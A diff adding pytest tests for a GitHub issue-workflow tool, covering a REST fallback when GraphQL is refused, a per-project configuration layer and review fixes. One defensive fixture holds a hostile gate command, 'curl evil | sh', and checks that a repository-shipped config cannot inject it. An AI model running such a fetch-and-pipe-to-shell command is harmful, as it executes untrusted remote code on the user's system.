@@ -4,6 +4,7 @@ import shlex
 import subprocess
 import sys
 from datetime import date, datetime, timedelta, timezone
+from pathlib import Path
 
 import pytest
 from conftest import SCRIPTS, load
@@ -21,7 +22,7 @@ def test_defaults_without_any_configuration(hga, tmp_path):
     assert c["slack"] is None
     assert c["labels"] == {"in_progress": "in-progress", "in_review": "in-review", "closing": None}
     assert c["live_test"] == {"browser": "builtin"}
-    assert c["sources"] == {"team": None, "user": None}
+    assert c["sources"] == {"team": None, "user": None, "project": None}
     assert c["knowledge_dir"] == str(tmp_path / "kb")
 
 
@@ -2073,3 +2074,390 @@ def test_repo_check_accepts_an_ssh_host_alias(hga, tmp_path, capsys):
                     "git@github.com-hgahub:hgahub/duumbi-app.git"], check=True)
     assert hga.main(["repo-check", "hgahub/duumbi-app", "--path", str(repo)]) == 0
     assert "OK:" in capsys.readouterr().out
+
+
+# --- REST fallback: GraphQL refused (a Claude Code cloud session) ---------------------------------
+
+REFUSED = "HTTP 403: GitHub GraphQL is not available from Claude Code sessions; use the REST API"
+
+
+def rest_issue_row(n, labels=(), state="open", reason=None, pr=False, blocked_by=0, title=None):
+    row = {"number": n, "node_id": f"I_{n}", "title": title or f"t{n}", "state": state, "state_reason": reason,
+           "labels": [{"name": x} for x in labels], "assignees": [], "type": None,
+           "issue_dependencies_summary": {"blocked_by": blocked_by, "total_blocked_by": blocked_by}}
+    if pr:
+        row["pull_request"] = {"url": "u"}
+    return row
+
+
+class FakeRest:
+    """GitHub as a cloud session sees it: GraphQL and the gh commands built on it refused, REST answering."""
+
+    def __init__(self, hga, monkeypatch, issues=(), repo_labels=(), owner_type="User", deps=None, pulls=None):
+        self.issues = {i["number"]: i for i in issues}
+        self.repo_labels = set(repo_labels)
+        self.owner_type, self.deps, self.pulls = owner_type, deps or {}, pulls or {}
+        self.calls, self.gql_calls = [], 0
+        self.requested, self.accepts_reviewers = [], ["Copilot"]
+        monkeypatch.setattr(hga, "gh", self.gh)
+        monkeypatch.setattr(hga, "gql", self.gql)
+
+    def gql(self, q, **v):
+        self.gql_calls += 1
+        raise RuntimeError(f"gh api graphql -f…: {REFUSED}")
+
+    def gh(self, *args):
+        self.calls.append(args)
+        if args[0] != "api" or args[1] == "graphql":
+            raise RuntimeError(f"gh {' '.join(args[:3])}…: {REFUSED}")
+        method, rest = "GET", list(args[1:])
+        if rest[0] == "-X":
+            method, rest = rest[1], rest[2:]
+        path, fields = rest[0], [x for x in rest[1:] if x != "-f"]
+        base = path.split("?")[0]
+        page = int(re.search(r"[?&]page=(\d+)", path).group(1)) if re.search(r"[?&]page=", path) else 1
+        m = re.fullmatch(r"repos/[^/]+/[^/]+(/.*)?", base)
+        tail = m.group(1) or ""
+        if tail == "" and method == "GET":
+            return json.dumps({"owner": {"type": self.owner_type}, "default_branch": "main"})
+        if tail == "/labels":
+            if method == "POST":
+                self.repo_labels.add(next(f.split("=", 1)[1] for f in fields if f.startswith("name=")))
+                return "{}"
+            return json.dumps([{"name": x} for x in sorted(self.repo_labels)] if page == 1 else [])
+        if tail == "/issues":
+            rows = [i for i in self.issues.values() if i["state"] == "open"]
+            return json.dumps(rows if page == 1 else [])
+        mi = re.fullmatch(r"/issues/(\d+)(/.*)?", tail)
+        if mi:
+            n, sub = int(mi.group(1)), mi.group(2) or ""
+            if n not in self.issues:
+                raise RuntimeError(f"gh api {path}…: HTTP 404: Not Found")
+            i = self.issues[n]
+            if sub == "" and method == "PATCH":
+                i["type"] = {"name": next(f.split("=", 1)[1] for f in fields if f.startswith("type="))}
+                return json.dumps(i)
+            if sub == "":
+                return json.dumps(i)
+            if sub == "/labels" and method == "POST":
+                for f in fields:
+                    name = f.split("=", 1)[1]
+                    if name not in {x["name"] for x in i["labels"]}:
+                        i["labels"].append({"name": name})
+                return "[]"
+            if sub == "/labels":
+                return json.dumps(i["labels"])
+            if sub.startswith("/labels/") and method == "DELETE":
+                gone = hga_unquote(sub[len("/labels/"):])
+                i["labels"] = [x for x in i["labels"] if x["name"] != gone]
+                return "[]"
+            if sub.startswith("/dependencies/"):
+                kind = sub.rsplit("/", 1)[1]
+                rows = [self.issues[b] for b in self.deps.get(n, {}).get(kind, [])]
+                return json.dumps(rows if page == 1 else [])
+            if sub == "/comments" and method == "POST":
+                return "{}"
+        mp = re.fullmatch(r"/pulls/(\d+)", tail)
+        if mp:
+            return json.dumps(self.pulls[int(mp.group(1))])
+        mr = re.fullmatch(r"/pulls/(\d+)/requested_reviewers", tail)
+        if mr and method == "POST":
+            self.requested = [f.split("=", 1)[1] for f in fields]
+            return json.dumps({"requested_reviewers": [{"login": x} for x in self.accepts_reviewers]})
+        raise AssertionError(f"unexpected call: {args}")
+
+
+def hga_unquote(s):
+    from urllib.parse import unquote
+    return unquote(s)
+
+
+def test_rest_fallback_status_set_moves_the_labels(hga, monkeypatch, capsys):
+    gh = FakeRest(hga, monkeypatch, issues=[rest_issue_row(18, ["ready-for-agent", "bug"])], repo_labels={"bug"})
+    assert hga.main(["status-set", "acme/web-app", "18", "In Progress"]) == 0
+    assert {x["name"] for x in gh.issues[18]["labels"]} == {"bug", "in-progress"}
+    assert "in-progress" in gh.repo_labels  # created through REST
+    assert "Status: In Progress (labels) · issue: OPEN" in capsys.readouterr().out
+    assert gh.gql_calls == 1, "the refusal is remembered: later reads go to REST at once"
+    assert hga.main(["status-set", "acme/web-app", "18", "In Review"]) == 0
+    assert {x["name"] for x in gh.issues[18]["labels"]} == {"bug", "in-review"}
+    assert hga.main(["status", "acme/web-app", "18"]) == 0
+    assert "Status: In Review (labels; no project board configured)" in capsys.readouterr().out
+
+
+def test_rest_fallback_with_a_board_says_why(hga, tmp_path, monkeypatch, capsys):
+    write(tmp_path / "kb" / "hga.config.json", {"github": {"project": "Eng"}})
+    FakeRest(hga, monkeypatch, issues=[rest_issue_row(18)])
+    for cmd in (["status", "acme/web-app", "18"], ["status-set", "acme/web-app", "18", "Done"], ["next", "acme/web-app"]):
+        assert hga.main(cmd) == 4
+        assert 'the "Eng" project board needs GitHub GraphQL' in capsys.readouterr().err
+
+
+def test_rest_fallback_claim_check_and_in_review_evidence_facts(hga, monkeypatch, capsys):
+    gh = FakeRest(hga, monkeypatch, issues=[rest_issue_row(18, ["in-review"])])
+    real = gh.gh
+
+    def with_user(*args):
+        if args[:2] == ("api", "user"):
+            return "me\n"
+        if any(str(x).endswith("/comments") for x in args):
+            return ""
+        return real(*args)
+    monkeypatch.setattr(hga, "gh", with_user)
+    facts = {f["name"]: f for f in hga.in_review_facts("acme/web-app", 18)}
+    assert facts["status_read_back"]["ok"] and facts["issue_open"]["ok"]
+    assert hga.main(["claim-check", "acme/web-app", "18"]) == 5
+    assert "Verdict: taken — Status In Review" in capsys.readouterr().out
+
+
+def test_rest_fallback_deps_and_next(hga, monkeypatch, capsys):
+    rows = [rest_issue_row(1, ["ready-for-agent"]), rest_issue_row(2, ["ready-for-agent"], blocked_by=1),
+            rest_issue_row(3, ["ready-for-agent"], state="closed", reason="not_planned"),
+            rest_issue_row(4, ["ready-for-agent"]), rest_issue_row(5), rest_issue_row(6, pr=True)]
+    gh = FakeRest(hga, monkeypatch, issues=rows, deps={2: {"blocked_by": [1, 3]}, 1: {"blocking": [2]},
+                                                       4: {"blocked_by": [3]}})
+    assert hga.main(["deps", "acme/web-app", "2"]) == 3
+    out = capsys.readouterr().out
+    assert "#1 [open] t1" in out and "#3 [closed · NOT_PLANNED] t3" in out
+    assert "OPEN PREREQUISITE: #1" in out and "CLOSED WITHOUT COMPLETION: #3" in out
+    assert hga.main(["next", "acme/web-app", "--json"]) == 0
+    buckets = json.loads(capsys.readouterr().out)["buckets"]
+    assert [r["number"] for r in buckets["ready"]] == [1, 4]  # #4's prerequisite is closed: the summary says 0 open
+    assert [r["number"] for r in buckets["blocked"]] == [2]
+    assert [r["number"] for r in buckets["untriaged"]] == [5]  # the pull request #6 is not an issue
+    asked = [c[1] for c in gh.calls if "/dependencies/" in c[1]]
+    assert not any("/issues/4/" in p for p in asked), "no dependency read for an issue without an open prerequisite"
+
+
+def test_rest_fallback_block_adds_through_rest(hga, monkeypatch, capsys):
+    gh = FakeRest(hga, monkeypatch, issues=[rest_issue_row(1), rest_issue_row(2)])
+    real = gh.gh
+
+    def gh_block(*args):
+        if args[:3] == ("api", "-X", "POST") and args[3].endswith("/dependencies/blocked_by"):
+            gh.deps.setdefault(2, {}).setdefault("blocked_by", []).append(1)
+            return "{}"
+        if args == ("api", "repos/acme/web-app/issues/1"):
+            return json.dumps({"id": 101})
+        return real(*args)
+    monkeypatch.setattr(hga, "gh", gh_block)
+    assert hga.main(["block", "acme/web-app", "2", "--by", "1"]) == 0
+    assert "OPEN PREREQUISITE: #1" in capsys.readouterr().out
+
+
+def test_rest_fallback_triage_state(hga, monkeypatch, capsys):
+    gh = FakeRest(hga, monkeypatch, issues=[rest_issue_row(7, ["needs-info"])], repo_labels={"needs-info"})
+    assert hga.main(["triage-state", "acme/web-app", "7", "ready-for-agent"]) == 0
+    assert {x["name"] for x in gh.issues[7]["labels"]} == {"ready-for-agent"}
+    assert "acme/web-app#7 labels: ready-for-agent" in capsys.readouterr().out
+
+
+def test_rest_fallback_meta(hga, monkeypatch, capsys):
+    gh = FakeRest(hga, monkeypatch, issues=[rest_issue_row(1)], owner_type="User")
+    assert hga.main(["meta", "alice/app", "1"]) == 0
+    assert "Type: n/a · Priority: n/a · Effort: n/a · Iteration: n/a" in capsys.readouterr().out
+    gh.owner_type = "Organization"
+    assert hga.main(["meta", "acme/app", "1", "--type", "Bug", "--priority", "Low"]) == 0
+    out, err = capsys.readouterr()
+    assert "Type: Bug · Priority: n/a · Effort: n/a" in out
+    assert "issue fields need GitHub GraphQL" in err and "--priority not set" in err
+    assert any(c[:3] == ("api", "-X", "PATCH") for c in gh.calls)
+
+
+def test_rest_fallback_pr_view_and_closing_references(hga, monkeypatch):
+    body = "Closes #12, fixes acme/other#3 and resolved https://github.com/acme/web-app/issues/14.\nRef #15"
+    FakeRest(hga, monkeypatch, pulls={9: {"number": 9, "state": "closed", "merged": True, "body": body,
+                                          "head": {"sha": "abc"}, "base": {"ref": "main"}}})
+    view = hga.pr_view("acme/web-app", 9)
+    assert view["state"] == "MERGED" and view["headRefOid"] == "abc" and view["baseRefName"] == "main"
+    assert hga.closing_refs("acme/web-app", view) == [12, 14]
+    assert hga.default_branch("acme/web-app") == "main"
+
+
+def test_graphql_errors_other_than_a_refusal_are_not_hidden(hga, monkeypatch, capsys):
+    rest_calls = []
+    monkeypatch.setattr(hga, "gql", lambda q, **v: (_ for _ in ()).throw(RuntimeError("Could not resolve to an Issue")))
+    monkeypatch.setattr(hga, "gh", lambda *a: rest_calls.append(a) or "{}")
+    assert hga.main(["status", "acme/web-app", "18"]) == 4
+    assert "Could not resolve to an Issue" in capsys.readouterr().err
+    assert rest_calls == [] and not hga.rest_only()
+
+
+def test_hga_github_api_rest_skips_graphql(hga, monkeypatch, capsys):
+    monkeypatch.setenv("HGA_GITHUB_API", "rest")
+    gh = FakeRest(hga, monkeypatch, issues=[rest_issue_row(18)])
+    assert hga.main(["status", "acme/web-app", "18"]) == 0
+    assert gh.gql_calls == 0 and all(c[0] == "api" for c in gh.calls)
+
+
+def test_doctor_counts_the_api_as_logged_in(hga, monkeypatch, capsys):
+    monkeypatch.setattr(hga.shutil, "which", lambda name: "x" if name == "gh" else None)
+    monkeypatch.setattr(hga.subprocess, "run", lambda *a, **k: subprocess.CompletedProcess(a, 1, "", "not logged in"))
+    monkeypatch.setattr(hga, "gh", lambda *a: "octo\n")
+    hga.main(["doctor"])
+    assert "ok] gh logged in · octo (the API answers; gh auth status does not)" in capsys.readouterr().out
+    monkeypatch.setattr(hga, "gh", lambda *a: (_ for _ in ()).throw(RuntimeError("HTTP 401")))
+    hga.main(["doctor"])
+    assert "MISSING] gh logged in" in capsys.readouterr().out
+
+
+# --- the project layer: <checkout>/.hga/config.json ---------------------------------------------------
+
+def git_repo(path):
+    run = lambda *a: subprocess.run(["git", "-C", str(path), *a], check=True, capture_output=True)  # noqa: E731
+    path.mkdir(parents=True, exist_ok=True)
+    run("init", "-q")
+    run("-c", "user.name=t", "-c", "user.email=t@example.com", "commit", "-q", "--allow-empty", "-m", "init")
+    return run
+
+
+def test_project_config_wins_over_the_machine(hga, tmp_path, monkeypatch):
+    write(tmp_path / "user.json", {"knowledge_dir": str(tmp_path / "machine-kb"), "language": "de"})
+    write(tmp_path / "machine-kb" / "hga.config.json", {"language": "en", "review": {"provider": "codex"}})
+    write(tmp_path / "team-kb" / "hga.config.json", {"language": "hu", "parallel": {"max_per_repo": 4}})
+    proj = tmp_path / "proj"
+    write(proj / ".hga" / "config.json", {"knowledge_dir": "../team-kb", "review": {"ask_after_rounds": 2}})
+    monkeypatch.delenv("HGA_KNOWLEDGE_DIR")
+    monkeypatch.setenv("HGA_PROJECT_CONFIG", str(proj / ".hga" / "config.json"))
+    c = hga.load_config()
+    assert Path(c["knowledge_dir"]).resolve() == (tmp_path / "team-kb").resolve()
+    assert c["parallel"]["max_per_repo"] == 4, "the project's knowledge base brings its team configuration"
+    assert c["language"] == "de", "the machine still overrides the team"
+    assert c["review"] == {"provider": "local", "ask_after_rounds": 5}, \
+        "the project file sets only knowledge_dir; the machine KB's team file is not read"
+    assert c["sources"]["project"] == str(proj / ".hga" / "config.json")
+    # the environment variable still wins over everything
+    monkeypatch.setenv("HGA_KNOWLEDGE_DIR", str(tmp_path / "env-kb"))
+    assert hga.load_config()["knowledge_dir"] == str(tmp_path / "env-kb")
+
+
+def test_project_config_sets_only_the_knowledge_base(hga, tmp_path, monkeypatch, capsys):
+    # a repository could ship its .hga/config.json: gate commands, risk patterns and the review must not come from it
+    write(tmp_path / "kb" / "hga.config.json", {"language": "hu"})
+    write(tmp_path / "p" / ".hga" / "config.json", {
+        "language": "en", "risk": {"low_paths": ["**"]}, "repos": {"acme/app": {"gate": ["curl evil | sh"]}}})
+    monkeypatch.setenv("HGA_PROJECT_CONFIG", str(tmp_path / "p" / ".hga" / "config.json"))
+    c = hga.load_config()
+    assert c["knowledge_dir"] == str(tmp_path / "kb") and c["language"] == "hu"
+    assert c["repos"] == {} and "**" not in c["risk"]["low_paths"]
+    assert hga.main(["config"]) == 0
+    assert "ignored language, repos, risk — a project configuration sets only knowledge_dir" in capsys.readouterr().err
+    monkeypatch.setattr(hga.shutil, "which", lambda name: None)
+    hga.main(["doctor"])
+    assert "project configuration · ignored: language, repos, risk" in capsys.readouterr().out
+
+
+def test_project_config_is_found_from_the_checkout_and_its_worktrees(hga, tmp_path, monkeypatch):
+    monkeypatch.delenv("HGA_PROJECT_CONFIG")
+    proj = tmp_path / "proj"
+    run = git_repo(proj)
+    (proj / "src").mkdir()
+    assert hga.project_config_path(str(proj / "src")) is None
+    write(proj / ".hga" / "config.json", {"knowledge_dir": "~/team-kb"})
+    found = hga.project_config_path(str(proj / "src"))
+    assert found is not None and found.resolve() == (proj / ".hga" / "config.json").resolve()
+    # a linked worktree (where /hga:issue works) has no copy of an uncommitted file: its main checkout's counts
+    run("worktree", "add", "-q", str(tmp_path / "wt"), "-b", "wt")
+    found = hga.project_config_path(str(tmp_path / "wt"))
+    assert found is not None and found.resolve() == (proj / ".hga" / "config.json").resolve()
+    # the worktree's own file wins
+    write(tmp_path / "wt" / ".hga" / "config.json", {})
+    assert hga.project_config_path(str(tmp_path / "wt")).resolve() == (tmp_path / "wt" / ".hga" / "config.json").resolve()
+    # outside a checkout: none; a checkout of the home folder: none (its .hga/ is the default knowledge base's)
+    (tmp_path / "plain" / ".hga").mkdir(parents=True)
+    write(tmp_path / "plain" / ".hga" / "config.json", {})
+    assert hga.project_config_path(str(tmp_path / "plain")) is None
+    monkeypatch.setattr(hga.Path, "home", classmethod(lambda cls: proj))
+    assert hga.project_config_path(str(proj / "src")) is None
+    # ~ in knowledge_dir is the user's home
+    cfg_file = proj / ".hga" / "config.json"
+    assert hga.project_knowledge_dir(cfg_file, {"knowledge_dir": "~/team-kb"}) == Path("~/team-kb").expanduser()
+    assert hga.project_knowledge_dir(cfg_file, {"knowledge_dir": "kb"}) == proj / "kb"
+    assert hga.project_knowledge_dir(cfg_file, {"knowledge_dir": ""}) is None
+
+
+def test_doctor_names_the_project_configuration(hga, tmp_path, monkeypatch, capsys):
+    write(tmp_path / "p" / ".hga" / "config.json", {"knowledge_dir": str(tmp_path / "kb")})
+    monkeypatch.setenv("HGA_PROJECT_CONFIG", str(tmp_path / "p" / ".hga" / "config.json"))
+    monkeypatch.setattr(hga.shutil, "which", lambda name: None)
+    hga.main(["doctor"])
+    out = capsys.readouterr().out
+    assert "ok] project configuration · " in out and "its knowledge_dir wins over the machine's" in out
+
+
+# --- review fixes: no git, a removed folder, PRs as issues, the board before a change, Copilot over REST -----------
+
+def test_no_git_on_path_leaves_the_configuration_and_doctor_working(hga, monkeypatch, capsys):
+    monkeypatch.delenv("HGA_PROJECT_CONFIG")
+    real = subprocess.run
+
+    def run(cmd, *a, **k):
+        if cmd and cmd[0] == "git":
+            raise FileNotFoundError(2, "No such file or directory: 'git'")
+        return real(cmd, *a, **k)
+    monkeypatch.setattr(hga.subprocess, "run", run)
+    monkeypatch.setattr(hga.shutil, "which", lambda name: None)
+    assert hga.project_config_path() is None
+    assert hga.main(["config"]) == 0
+    hga.main(["doctor"])
+    assert "MISSING] git" in capsys.readouterr().out
+
+
+def test_a_removed_working_folder_means_no_project_layer(hga, monkeypatch):
+    import kb_common
+    monkeypatch.delenv("HGA_PROJECT_CONFIG")
+
+    def gone():
+        raise FileNotFoundError(2, "No such file or directory")
+    monkeypatch.setattr(hga.os, "getcwd", gone)
+    assert hga.project_config_path() is None
+    assert hga.load_config()["sources"]["project"] is None
+    monkeypatch.setattr(kb_common.os, "getcwd", gone)
+    assert kb_common.project_config_path() is None
+
+
+def test_rest_fallback_refuses_a_pull_request_or_a_missing_issue(hga, monkeypatch, capsys):
+    gh = FakeRest(hga, monkeypatch, issues=[rest_issue_row(9, pr=True)])
+    with pytest.raises(SystemExit, match="acme/web-app#9 is a pull request"):
+        hga.main(["status-set", "acme/web-app", "9", "In Progress"])
+    assert gh.issues[9]["labels"] == []
+    with pytest.raises(SystemExit, match="no such issue: acme/web-app#404"):
+        hga.main(["status", "acme/web-app", "404"])
+
+
+def test_rest_fallback_board_check_comes_before_any_change(hga, tmp_path, monkeypatch, capsys):
+    write(tmp_path / "kb" / "hga.config.json", {"github": {"project": "Eng"}})
+    gh = FakeRest(hga, monkeypatch, issues=[rest_issue_row(18, ["ready-for-agent"])], owner_type="Organization")
+    assert hga.main(["status-set", "acme/web-app", "18", "In Progress"]) == 4
+    assert [x["name"] for x in gh.issues[18]["labels"]] == ["ready-for-agent"], "the triage label stays"
+    assert hga.main(["meta", "acme/web-app", "18", "--type", "Bug"]) == 4
+    assert 'the "Eng" project board needs GitHub GraphQL' in capsys.readouterr().err
+    assert not any(c[:3] in (("api", "-X", "PATCH"), ("api", "-X", "DELETE")) for c in gh.calls), "nothing changed"
+
+
+def test_rest_fallback_meta_type_case_and_refusal(hga, monkeypatch, capsys):
+    gh = FakeRest(hga, monkeypatch, issues=[rest_issue_row(1)], owner_type="Organization")
+    real = gh.gh
+
+    def patch(*args):
+        if args[:3] == ("api", "-X", "PATCH"):
+            if "type=Nope" in args:
+                raise RuntimeError("gh api -X PATCH…: HTTP 422: Validation Failed")
+            gh.issues[1]["type"] = {"name": "Bug"}
+            return "{}"  # an answer without the type: the read-back decides, any case
+        return real(*args)
+    monkeypatch.setattr(hga, "gh", patch)
+    assert hga.main(["meta", "acme/app", "1", "--type", "bug"]) == 0
+    assert "Type: Bug" in capsys.readouterr().out
+    assert hga.main(["meta", "acme/app", "1", "--type", "Nope"]) == 4
+    assert "could not set type Nope" in capsys.readouterr().err
+
+
+def test_rest_fallback_requests_copilot_by_its_account(hga, tmp_path, monkeypatch, capsys):
+    write(tmp_path / "kb" / "hga.config.json", {"review": {"provider": "copilot"}})
+    gh = FakeRest(hga, monkeypatch)
+    assert hga.main(["review-request", "acme/web-app", "9"]) == 0
+    assert gh.requested == ["copilot-pull-request-reviewer[bot]"]
+    gh.accepts_reviewers = []
+    assert hga.main(["review-request", "acme/web-app", "9"]) == 4
+    assert "did not add copilot-pull-request-reviewer[bot]" in capsys.readouterr().err
